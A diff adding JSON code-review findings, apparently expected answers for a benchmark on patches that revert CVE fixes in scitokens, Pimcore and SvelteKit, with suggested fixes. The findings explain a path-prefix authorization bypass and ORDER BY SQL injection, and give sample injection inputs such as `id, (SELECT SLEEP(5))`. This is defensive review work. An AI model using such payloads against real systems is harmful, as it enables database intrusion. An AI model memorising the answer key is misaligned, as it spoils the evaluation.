+    "issue_content": "Replacing `_scope_path_matches` with a bare `startswith` removes the path-boundary check. A token scoped to `read:/foo` now authorizes a request for `/foobar` or `/foo-secret/file`, because the string prefix matches even though it is a different directory. This lets a token read or write sibling paths it was never granted. The removed helper only matched an exact path, a path under `allowed_path + '/'`, or the root.\n",
+    "start_line": 696,
+    "end_line": 696,
+    "existing_code": "if (self._test_authz == authz) and norm_requested_path.startswith(norm_path):\n",
+    "improved_code": "if (self._test_authz == authz) and self._scope_path_matches(norm_requested_path, norm_path):\n"
+   },
+   {
+    "relevant_file": "src/scitokens/scitokens.py\n",
+    "issue_header": "Authorization Bypass\n",
+    "issue_content": "The same prefix-only comparison is used for space-separated `scope` claims in `_validate_scope`. A scope like `read:/data` also grants `/data2` and `/database/private`. Restore the boundary-aware matching.\n",
+    "start_line": 716,
+    "end_line": 716,
+    "existing_code": "if (self._test_authz == authz) and norm_requested_path.startswith(norm_path):\n",
+    "improved_code": "if (self._test_authz == authz) and self._scope_path_matches(norm_requested_path, norm_path):\n"
+   }
+  ],
+  "security_concerns": "Improper authorization: scope path matching in `Enforcer` now uses a plain string `startswith`. A token granted `read:/foo` is accepted for `/foobar` or `/foo-private/x`, so it can reach sibling paths outside its granted scope. Restoring the `_scope_path_matches` helper, which requires an exact match or a `/` boundary, fixes this.\n"
+ },
+ "revert-cve-2023-3820-pimcore-order-key": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "bundles/AdminBundle/Helper/GridHelperService.php\n",
+    "issue_header": "SQL Injection\n",
+    "issue_content": "The `~` branch now builds the ORDER BY key by concatenating the two parts of the request-supplied sort key with no identifier quoting. `$doNotQuote` is set to true, so nothing quotes it later. A crafted sort key such as `x~y, (SELECT ...)` or one containing a subquery or comment is inserted verbatim into the SQL. The previous code quoted each part with `quoteIdentifier`. Quote each part again.\n",
+    "start_line": 578,
+    "end_line": 578,
+    "existing_code": "$orderKey = $orderKeyParts[0].'.'.$orderKeyParts[1];\n",
+    "improved_code": "$db = Db::get();\n$orderKey = $db->quoteIdentifier($orderKeyParts[0]) . '.' . $db->quoteIdentifier($orderKeyParts[1]);\n"
+   },
+   {
+    "relevant_file": "bundles/AdminBundle/Helper/GridHelperService.php\n",
+    "issue_header": "SQL Injection\n",
+    "issue_content": "In the default branch, the user-supplied `$orderKey` is appended to the table name without quoting, and `$doNotQuote = true` skips later quoting. A sort key containing SQL (for example `id, (SELECT SLEEP(5))`) reaches the ORDER BY clause unescaped. The removed code quoted it with `quoteIdentifier`.\n",
+    "start_line": 582,
+    "end_line": 582,
+    "existing_code": "$orderKey = $list->getDao()->getTableName().'.'.$orderKey;\n",
+    "improved_code": "$orderKey = $list->getDao()->getTableName() . '.' . Db::get()->quoteIdentifier($orderKey);\n"
+   },
+   {
+    "relevant_file": "models/Document/PageSnippet.php\n",
+    "issue_header": "Behavior Change\n",
+    "issue_content": "The old code returned the cached `inheritedEditables[$name]` whenever the key existed. The new code treats a cached null or falsy value as a miss. It then queries the content main document again on every call and can overwrite the cache entry. Editables that are known to be missing now trigger repeated lookups, and a different result is possible.\n",
+    "start_line": 417,
+    "end_line": 421
+   }
+  ],
+  "security_concerns": "SQL injection: In `GridHelperService.php`, the ORDER BY key comes from the request. It is now concatenated without identifier quoting in the `~` branch (`$orderKeyParts[0].'.'.$orderKeyParts[1]`) and in the default branch (`tableName.'.'.$orderKey`). Because `$doNotQuote` is true, no later escaping happens, so a crafted sort parameter can inject arbitrary SQL into the ORDER BY clause.\n"
+ },
+ "revert-cve-2026-40074-sveltekit-redirect-header": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "packages/kit/src/exports/internal/index.js\n",
+    "issue_header": "Removed Validation\n",
+    "issue_content": "The constructor no longer checks that `location` can be used as an HTTP header value. A `Redirect` built with a location containing invalid header characters (for example non-Latin1 characters or newlines) is now created without any error. The failure only appears later, when the response headers are built, as a generic `TypeError` from `Headers`. The error then no longer points at the `redirect()` call, and the clear \"Invalid redirect location ...\" message is gone. This change is unrelated to the typing change in the PR title and description, so it looks accidental. Restore the check unless the removal is intentional.\n",
+    "start_line": 29,
+    "end_line": 31,
+    "existing_code": "\tconstructor(status, location) {\n\t\tthis.status = status;\n\t\tthis.location = location;\n",
+    "improved_code": "\tconstructor(status, location) {\n\t\ttry {\n\t\t\tnew Headers({ location });\n\t\t} catch {\n\t\t\tthrow new Error(\n\t\t\t\t`Invalid redirect location ${JSON.stringify(location)}: ` +\n\t\t\t\t\t'this string contains characters that cannot be used in HTTP headers'\n\t\t\t);\n\t\t}\n\n\t\tthis.status = status;\n\t\tthis.location = location;\n"
+   },
+   {
+    "relevant_file": "packages/kit/src/exports/public.d.ts\n",
+    "issue_header": "Type Regression\n",
+    "issue_content": "Wrapping the checks in `[T] extends [...]` stops them from distributing. For an optional array field such as `T = string[] | undefined`, the earlier `NonNullable<T> extends ...` branch does not match, and `[T] extends [string[] | File[]]` and `[T] extends [Array<infer U>]` now fail too, because `undefined` is part of `T`. The type falls through to the object branch. Optional array fields then get the keys of `string[]` (`length`, `push`, ...) instead of `RemoteFormField<T> & { [K in number]: ... }`. Previously the union distributed and the array member was handled correctly. Use `NonNullable<T>` inside the tuple checks, or keep distribution for these branches.\n",
+    "start_line": 2017,
+    "end_line": 2019,
+    "existing_code": "\t\t\t\t[T] extends [string[] | File[]]\n\t\t\t\t? RemoteFormField<T> & { [K in number]: RemoteFormField<T[number]> }\n\t\t\t\t: [T] extends [Array<infer U>]\n",
+    "improved_code": "\t\t\t\t[NonNullable<T>] extends [string[] | File[]]\n\t\t\t\t? RemoteFormField<T> & { [K in number]: RemoteFormField<NonNullable<T>[number]> }\n\t\t\t\t: [NonNullable<T>] extends [Array<infer U>]\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ }
+}
